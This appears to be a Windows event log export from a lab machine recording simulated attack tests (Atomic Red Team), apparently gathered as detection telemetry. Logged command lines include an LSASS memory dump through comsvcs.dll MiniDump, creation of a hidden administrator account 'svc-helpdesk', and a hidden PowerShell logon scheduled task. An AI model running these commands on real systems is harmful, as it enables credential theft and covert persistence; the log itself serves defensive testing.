+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (76 of 84): sG/jXYcq8ijhi9qQb3og2co84tjNBxZb/0IRS1ozt427pffta9EXZU54PibHargpbJu+j+PZdAmYBjYclojz2D4BM7is5hrwgdixGl
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (77 of 84): QUUMVW5mz0+LKqmd1LgE8AOmdZnxvtqSPw9nXVyxQ5AbxTUWm3lwfV26/k7Y3SFioksP+iJylwjWHOk0AU2Y9I4o2gxsobQMkbuZmx
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (78 of 84): mFm8QmPpZfMGaPzud9CdHv03a99LPSLX3mXsO6VWXG4XluD3Kh+Om+u8IVZLvcsjIwWVn/a+AQL3wgjiupa16UPgZO1god3Sl9IknS
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (79 of 84): kt4B4gW4InymLuEbIueKKs4J5g9AvYbz33jFVXkzijz/XcS7Q0xYx+FJgGVvAn7hWyJ1j5Xdwb9LIGvRzl3qGuFnfcUe5jq9xPcH+i
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (80 of 84): gCVf/3d9AafiTC11BqwZ8Pf54nPnswYPPPL/tYzZLFiUPLX779uta/73dmtssYcx8OMES6htWfL/52qzCjS2qjaf7/8dLswFtB38d/
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (81 of 84): RoiGXjb4A/CGiIh4zPA38Y0BCPGF8A/hsG/WWZVxtfAv6bgIZ41PgK8NcAGuIx46vA/wegIV5r/D3w3wI0xOuNbwB/A6Ah3mj8A/A3
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (82 of 84): UbTzSQWlmwUreiqpnIDCPtcVx1MA8pDJ3jFauwmYnhqTjgOpTZRtAxMhuqhxxYr2Pf0Wx3GMXL0CmVkIrnRcj6UmhyfVTo8STMrZpE
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (83 of 84): lKym1uWHRtrn9ADpiFrNncsLQs0Tqgj9hJapoFZWkU6/NyVjSLRlGbF3RVCQzWo9t5dIDU8uC9vqnh3jXoCrDtDUtvvra60q6KSmxY
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (84 of 84): pa5du5a6du9eOoD3T7a0LLaZ4l8EvGcRZwfgPHb69PtlP/zhLfvk5HvrkXYCND2+devVTWY6kL4F6f7ioYdWHu3tXfpSe/viTv1dQ8
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): { Test-Path -Path $_ }  ScriptBlock ID: 29b4c53c-a3b2-4691-b020-159a50259043 Path: 
+"Nov 27, 2026 2:46:53 PM",Sysmon,22,raw.githubusercontent.com
+"Nov 27, 2026 2:46:53 PM",Sysmon,3,185.199.109.133
+"Nov 27, 2026 2:46:54 PM",Sysmon,22,_ldap._tcp.dc._msdcs.vm-victim01
+"Nov 27, 2026 2:47:02 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): $global:?  ScriptBlock ID: 6b408737-69d2-48b5-99d2-ab8a9b0d39ec Path: 
+"Nov 27, 2026 2:47:02 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:02 PM",Sysmon,1,"""C:\Windows\system32\HOSTNAME.EXE"""
+"Nov 27, 2026 2:47:02 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:02 PM",Sysmon,1,"""C:\Windows\system32\whoami.exe"""
+"Nov 27, 2026 2:47:02 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:02 PM",Sysmon,1,"""powershell.exe"" & {Remove-Item $env:Temp\*BloodHound.zip -Force}"
+"Nov 27, 2026 2:47:02 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:02 PM",Sysmon,11,C:\Users\labadmin\AppData\Local\Temp\2\__PSScriptPolicyTest_fhh0zdrj.kuq.ps1
+"Nov 27, 2026 2:47:02 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): & {Remove-Item $env:Temp\*BloodHound.zip -Force}  ScriptBlock ID: 0fd19930-d3ae-45d3-ace9-248823bdf80d P
+"Nov 27, 2026 2:47:02 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): {Remove-Item $env:Temp\*BloodHound.zip -Force}  ScriptBlock ID: 10b50960-9598-426f-a897-0552ead2a918 Pat
+"Nov 27, 2026 2:47:02 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): $global:?  ScriptBlock ID: 28a493e5-584c-4749-8c15-889775db5355 Path: 
+"Nov 27, 2026 2:47:03 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): function Test-IncludesTerraform($AT, $testCount) {             $AT = $AT.ToUpper()             $pathToTe"
+"Nov 27, 2026 2:47:03 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): prompt  ScriptBlock ID: 10da176a-1e0a-4053-99bf-dd33524ca500 Path: 
+"Nov 27, 2026 2:47:06 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): Invoke-AtomicTest T1003.001 -TestNumbers 2 -GetPrereqs Invoke-AtomicTest T1003.001 -TestNumbers 2 Invoke
+"Nov 27, 2026 2:47:06 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:06 PM",Sysmon,1,"""C:\Windows\system32\HOSTNAME.EXE"""
+"Nov 27, 2026 2:47:06 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:06 PM",Sysmon,1,"""C:\Windows\system32\whoami.exe"""
+"Nov 27, 2026 2:47:07 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:07 PM",Sysmon,1,"""C:\Windows\system32\HOSTNAME.EXE"""
+"Nov 27, 2026 2:47:07 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:07 PM",Sysmon,1,"""C:\Windows\system32\whoami.exe"""
+"Nov 27, 2026 2:47:07 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:07 PM",Sysmon,1,"""powershell.exe"" & {C:\Windows\System32\rundll32.exe C:\windows\System32\comsvcs.dll, MiniDump (Get-Process lsass).id $env:TEMP\lsass-comsvcs.dmp full}"
+"Nov 27, 2026 2:47:07 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:07 PM",Sysmon,11,C:\Users\labadmin\AppData\Local\Temp\2\__PSScriptPolicyTest_hvvovj4a.ose.ps1
+"Nov 27, 2026 2:47:07 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): & {C:\Windows\System32\rundll32.exe C:\windows\System32\comsvcs.dll, MiniDump (Get-Process lsass).id $en"
+"Nov 27, 2026 2:47:07 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): {C:\Windows\System32\rundll32.exe C:\windows\System32\comsvcs.dll, MiniDump (Get-Process lsass).id $env:"
+"Nov 27, 2026 2:47:07 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:07 PM",Sysmon,1,"""C:\Windows\System32\rundll32.exe"" C:\windows\System32\comsvcs.dll MiniDump 716 C:\Users\labadmin\AppData\Local\Temp\2\lsass-comsvcs.dmp full"
+"Nov 27, 2026 2:47:07 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): $global:?  ScriptBlock ID: 7781a06b-9a2f-470d-81b6-91138f9018ae Path: 
+"Nov 27, 2026 2:47:07 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:07 PM",Sysmon,1,"""C:\Windows\system32\HOSTNAME.EXE"""
+"Nov 27, 2026 2:47:07 PM",Sysmon,11,C:\Users\labadmin\AppData\Local\Temp\2\lsass-comsvcs.dmp
+"Nov 27, 2026 2:47:07 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:07 PM",Sysmon,1,"""C:\Windows\system32\whoami.exe"""
+"Nov 27, 2026 2:47:08 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:08 PM",Sysmon,1,"""powershell.exe"" & {Remove-Item $env:TEMP\lsass-comsvcs.dmp -ErrorAction Ignore}"
+"Nov 27, 2026 2:47:08 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:08 PM",Sysmon,11,C:\Users\labadmin\AppData\Local\Temp\2\__PSScriptPolicyTest_2y1fh5df.hze.ps1
+"Nov 27, 2026 2:47:08 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): & {Remove-Item $env:TEMP\lsass-comsvcs.dmp -ErrorAction Ignore}  ScriptBlock ID: 63a3fa3a-de1c-489c-bd27
+"Nov 27, 2026 2:47:09 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): {Remove-Item $env:TEMP\lsass-comsvcs.dmp -ErrorAction Ignore}  ScriptBlock ID: 99dfcc78-54a6-4def-a085-b
+"Nov 27, 2026 2:47:09 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): $global:?  ScriptBlock ID: e7907740-1a69-4029-b5e6-600e9ed8d556 Path: 
+"Nov 27, 2026 2:47:09 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): prompt  ScriptBlock ID: f32aeee8-7e29-4069-ad13-0d3dabb29dc9 Path: 
+"Nov 27, 2026 2:47:19 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): net user svc-helpdesk * /add net localgroup Administrators svc-helpdesk /add schtasks /create /tn ""Windo"
+"Nov 27, 2026 2:47:19 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:19 PM",Sysmon,1,"""C:\Windows\system32\net.exe"" user svc-helpdesk * /add"
+"Nov 27, 2026 2:47:19 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:19 PM",Sysmon,1,C:\Windows\system32\net1 user svc-helpdesk * /add
+"Nov 27, 2026 2:47:31 PM",Security,4720,4720 4720 - A user account was created.
+"Nov 27, 2026 2:47:31 PM",Security,4732,4732 4732 - A member was added to a security-enabled local group.
+"Nov 27, 2026 2:47:31 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:31 PM",Sysmon,1,"""C:\Windows\system32\net.exe"" localgroup Administrators svc-helpdesk /add"
+"Nov 27, 2026 2:47:31 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:31 PM",Sysmon,1,C:\Windows\system32\net1 localgroup Administrators svc-helpdesk /add
+"Nov 27, 2026 2:47:31 PM",Security,4732,4732 4732 - A member was added to a security-enabled local group.
+"Nov 27, 2026 2:47:31 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:47:31 PM",Sysmon,1,"""C:\Windows\system32\schtasks.exe"" /create /tn WindowsHealthCheck /tr ""powershell.exe -NoProfile -WindowStyle Hidden -Command Write-Output hi"" /sc onlogon /f"
+"Nov 27, 2026 2:47:31 PM",Sysmon,11,C:\Windows\System32\Tasks\WindowsHealthCheck
+"Nov 27, 2026 2:47:31 PM",Security,4698,4698 4698 - A scheduled task was created.
+"Nov 27, 2026 2:47:31 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): prompt  ScriptBlock ID: 87c40bcb-66b0-469b-a910-799f0c690913 Path: 
+"Nov 27, 2026 2:48:14 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:48:14 PM",Sysmon,1,"""C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26100.4-0\MpCmdRun.exe"" SignatureUpdate -ScheduleJob -RestrictPrivileges"
+"Nov 27, 2026 2:48:14 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:48:14 PM",Sysmon,11,C:\Windows\System32\Tasks\Microsoft\Windows\Windows Defender\Windows Defender Scheduled Scan
+"Nov 27, 2026 2:48:14 PM",Security,4698,4698 4698 - A scheduled task was created.
+"Nov 27, 2026 2:48:14 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:48:14 PM",Sysmon,1,"""C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26100.4-0\MpCmdRun.exe"" SignaturesUpdateService -ScheduleJob -UnmanagedUpdate"
+"Nov 27, 2026 2:48:14 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:48:16 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:48:23 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:48:23 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:48:24 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:48:24 PM",Sysmon,1,"""C:\Windows\system32\wuauclt.exe"" /DeploymentHandlerFullPath C:\Windows\SYSTEM32\UpdateDeploy.dll /ClassId 2fb58eb2-97d2-4712-b7f1-04503d3be071 /RunHandlerComServer"
+"Nov 27, 2026 2:48:24 PM",Sysmon,11,C:\Windows\SoftwareDistribution\Download\Install\AM_Delta_Patch_1.463.488.0.exe
+"Nov 27, 2026 2:48:24 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:48:24 PM",Sysmon,1,"""C:\Windows\SoftwareDistribution\Download\Install\AM_Delta_Patch_1.463.488.0.exe"" WD /q"
+"Nov 27, 2026 2:48:25 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:48:25 PM",Sysmon,1,C:\Windows\system32\MpSigStub.exe /stub 1.1.24010.2001 /payload 1.463.490.0 /MpWUStub /program C:\Windows\SoftwareDistribution\Download\Install\AM_Delta_Patch_1.463.488.0.exe WD /q
+"Nov 27, 2026 2:48:25 PM",Sysmon,13,\REGISTRY\A\{3f7f46ee-c6dc-95ac-09d6-eac9dfbe52d1}\Root\InventoryApplicationFile\am_delta_patch_1|276944cd8f983818\LowerCaseLongPath
+"Nov 27, 2026 2:48:25 PM",Sysmon,13,\REGISTRY\A\{3f7f46ee-c6dc-95ac-09d6-eac9dfbe52d1}\Root\InventoryApplicationFile\am_delta_patch_1|276944cd8f983818\Publisher
+"Nov 27, 2026 2:48:25 PM",Sysmon,13,\REGISTRY\A\{3f7f46ee-c6dc-95ac-09d6-eac9dfbe52d1}\Root\InventoryApplicationFile\am_delta_patch_1|276944cd8f983818\LinkDate
+"Nov 27, 2026 2:48:25 PM",Sysmon,13,\REGISTRY\A\{3f7f46ee-c6dc-95ac-09d6-eac9dfbe52d1}\Root\InventoryApplicationFile\am_delta_patch_1|276944cd8f983818\BinProductVersion
+"Nov 27, 2026 2:48:26 PM",Sysmon,11,C:\ProgramData\Microsoft\Windows Defender\Definition Updates\{31D761F6-0EC0-4A0A-811E-27E812DDE303}\mpengine.dll
+"Nov 27, 2026 2:48:37 PM",Sysmon,13,HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\DefenderAgentScan.exe\MitigationOptions
